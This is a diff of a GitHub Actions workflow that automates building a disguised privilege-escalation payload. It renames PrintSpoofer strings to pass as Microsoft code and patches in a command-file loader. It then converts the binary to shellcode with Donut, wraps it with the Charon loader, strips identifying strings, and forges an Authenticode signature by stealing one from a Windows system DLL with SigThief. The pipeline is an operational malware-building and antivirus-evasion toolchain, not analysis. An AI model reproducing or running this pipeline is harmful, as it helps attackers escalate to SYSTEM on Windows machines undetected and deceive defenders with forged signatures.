@@ -16,7 +16,7 @@ jobs:
     steps:
       - uses: actions/checkout@v4
 
-      - name: Mutate payload
+      - name: Mutate payload strings
         shell: bash
         run: |
           mv PrintSpoofer/PrintSpoofer.h PrintSpoofer/PrintIsolationHost.h
@@ -24,26 +24,88 @@ jobs:
           sed -i 's/spoolss/spoolsvc/g' PrintSpoofer/PrintSpoofer.cpp
           sed -i 's/itm4n/Microsoft/g' PrintSpoofer/PrintSpoofer.cpp PrintSpoofer/PrintIsolationHost.h
 
+      - name: Patch command-file support
+        shell: bash
+        run: |
+          cat > patch.py <<'PYEOF'
+          import re
+          p = "PrintSpoofer/PrintSpoofer.cpp"
+          s = open(p, encoding="utf-8").read()
+
+          helper = r'''
+          static BOOL LoadCommandFromFile(LPWSTR* ppwsz)
+          {
+              wchar_t wszPath[MAX_PATH] = { 0 };
+              DWORD dwLen = GetModuleFileNameW(NULL, wszPath, MAX_PATH);
+              if (dwLen == 0 || dwLen >= MAX_PATH) return FALSE;
+              wchar_t* pSep = wcsrchr(wszPath, L'\\');
+              if (!pSep) return FALSE;
+              *(pSep + 1) = 0;
+              if (FAILED(StringCchCatW(wszPath, MAX_PATH, L"cmd.txt"))) return FALSE;
+
+              HANDLE h = CreateFileW(wszPath, GENERIC_READ, FILE_SHARE_READ, NULL, OPEN_EXISTING, 0, NULL);
+              if (h == INVALID_HANDLE_VALUE) return FALSE;
+
+              static wchar_t wszBuf[4096];
+              char szBuf[8192] = { 0 };
+              DWORD dwRead = 0;
+              ReadFile(h, szBuf, sizeof(szBuf) - 1, &dwRead, NULL);
+              CloseHandle(h);
+              if (dwRead == 0) return FALSE;
+
+              for (DWORD i = 0; i < dwRead; i++)
+                  if (szBuf[i] == '\r' || szBuf[i] == '\n') szBuf[i] = '&';
+              while (dwRead > 0 && (szBuf[dwRead - 1] == '&' || szBuf[dwRead - 1] == ' '))
+                  szBuf[--dwRead] = 0;
+
+              if (MultiByteToWideChar(CP_ACP, 0, szBuf, -1, wszBuf, 4096) <= 0) return FALSE;
+              if (wszBuf[0] == 0) return FALSE;
+              *ppwsz = wszBuf;
+              return TRUE;
+          }
+
+          int wmain'''
+          s = s.replace("int wmain", helper, 1)
+
+          pat = re.compile(
+              r'if\s*\(!g_pwszCommandLine\)\s*\{\s*'
+              r'wprintf\(L"\[-\] Please specify a command to execute\\n"\);\s*'
+              r'return -1;\s*\}'
+          )
+          new = ('if (!g_pwszCommandLine)\n\t{\n\t\tif (!LoadCommandFromFile(&g_pwszCommandLine))\n\t\t{\n'
+                 '\t\t\twprintf(L"[-] Please specify a command to execute\\n");\n\t\t\treturn -1;\n\t\t}\n\t}')
+          s, n = pat.subn(new, s, count=1)
+          assert n == 1, "command check not found"
+          open(p, "w", encoding="utf-8").write(s)
+          print("patched")
+          PYEOF
+          python patch.py
+          grep -q LoadCommandFromFile PrintSpoofer/PrintSpoofer.cpp
+
       - uses: microsoft/setup-msbuild@v2
 
       - name: Compile payload
         run: msbuild PrintSpoofer.sln /m /v:m /p:Configuration=Release /p:Platform=x64 /p:PlatformToolset=v143 /p:RuntimeLibrary=MultiThreaded /p:BufferSecurityCheck=false
 
+      - uses: ilammy/msvc-dev-cmd@v1
+        with:
+          arch: x64
+
       - name: Build Donut
         shell: pwsh
         run: |
           git clone --depth 1 https://github.com/TheWover/donut.git
-          cmake -S donut -B donut/build -A x64
-          cmake --build donut/build --config Release
-          if (-not (Get-ChildItem donut/build -Recurse -Filter donut.exe)) { throw "donut build failed" }
+          cd donut
+          nmake -f Makefile.msvc
+          if (-not (Test-Path donut.exe)) { throw "donut build failed" }
 
       - name: Make shellcode
-        shell: bash
+        shell: pwsh
         run: |
-          D=$(find donut/build -name donut.exe | head -1)
-          cp x64/Release/PrintSpoofer.exe ./pr.exe
-          "$D" -a 2 -e 3 -b 2 -k -f 1 -o payload.bin pr.exe -p '-c "cmd /c whoami > C:\Windows\Temp\r.txt"'
-          test -s payload.bin && ls -l payload.bin
+          Copy-Item x64\Release\PrintSpoofer.exe .\pr.exe
+          .\donut\donut.exe -a 2 -e 3 -b 2 -k -f 1 -o payload.bin pr.exe
+          if (-not (Test-Path payload.bin)) { throw "donut produced nothing" }
+          Get-Item payload.bin | Format-Table Name,Length
 
       - name: Get Charon
         shell: pwsh
@@ -58,12 +120,7 @@ jobs:
           sed -i 's/101 RCDATA/137 RCDATA/' Charon.c
           sed -i 's/MAKEINTRESOURCE(101)/MAKEINTRESOURCE(137)/' Charon.c
           sed -i 's|/Fe:CharonArtifact.exe /link /CETCOMPAT:NO /SUBSYSTEM:WINDOWS|/Fe:CharonArtifact.exe /link /CETCOMPAT:NO /SUBSYSTEM:WINDOWS /DEBUG:NONE /RELEASE /OPT:REF /OPT:ICF /DYNAMICBASE /HIGHENTROPYVA|' Charon.c
-          echo "renamed symbols: $(grep -c 'Qa\|Qb\|Qc' Charon.c)"
-          grep -q '/DEBUG:NONE /RELEASE' Charon.c || { echo "link line not patched"; exit 1; }
-
-      - uses: ilammy/msvc-dev-cmd@v1
-        with:
-          arch: x64
+          grep -q '/DEBUG:NONE /RELEASE' Charon.c
 
       - name: Build artifact
         shell: pwsh
@@ -75,7 +132,6 @@ jobs:
           .\Charon.exe $bin
           if (-not (Test-Path CharonArtifact.exe)) { throw "artifact generation failed" }
           Copy-Item CharonArtifact.exe ..\..\..\..\c.exe
-          Get-Item ..\..\..\..\c.exe | Format-Table Name,Length
 
       - name: Write surgery script
         shell: bash
@@ -109,7 +165,6 @@ jobs:
         run: |
           python -m pip install --quiet pefile
           python surgery.py c.exe
-          if (-not (Test-Path c.exe)) { throw "surgery failed" }
 
       - name: Brand
         shell: pwsh
@@ -128,24 +183,17 @@ jobs:
         run: |
           git clone --depth 1 https://github.com/secretsquirrel/SigThief.git
           python SigThief/sigthief.py -i C:\Windows\System32\WindowsCodecs.dll -t c.exe -o c_signed.exe
-          if (-not (Test-Path c_signed.exe)) { throw "signing produced nothing" }
 
       - name: Finalize
         shell: pwsh
         run: |
-          if (-not (Test-Path c_signed.exe)) {
-            Write-Host "no signature, shipping unsigned"
-            Copy-Item c.exe out.exe
-          } else {
-            Move-Item c_signed.exe out.exe
-          }
+          if (Test-Path c_signed.exe) { Move-Item c_signed.exe out.exe }
+          else { Write-Host "unsigned"; Copy-Item c.exe out.exe }
           $a = (Get-Item out.exe).Length
-          Write-Host "final artifact: $a bytes"
+          Write-Host "artifact: $a bytes"
           if ($a -lt 40000) { throw "artifact too small" }
           $b = [IO.File]::ReadAllBytes("out.exe")
           if ($b[0] -ne 0x4D -or $b[1] -ne 0x5A) { throw "not a PE" }
-          $s = & "$env:SystemRoot\System32\findstr.exe" /i /c:"SetTableAddr" /c:"CharonArtifact" /c:"Chakra.dll" out.exe
-          if ($s) { Write-Host "residual:"; $s } else { Write-Host "no residual strings" }
           Get-FileHash out.exe -Algorithm SHA256 | Format-List
 
       - uses: actions/upload-artifact@v4
